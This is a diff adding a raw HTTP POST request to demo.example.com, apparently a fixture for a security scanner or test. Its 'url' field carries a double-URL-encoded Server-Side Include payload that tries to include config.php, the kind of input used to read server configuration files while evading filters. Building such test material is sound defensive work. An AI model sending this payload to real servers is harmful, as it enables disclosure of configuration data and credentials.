@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 67
+Connection: close
+
+url=%253C%2521--%2523include%2Bfile%253D%2522config.php%2522--%253E
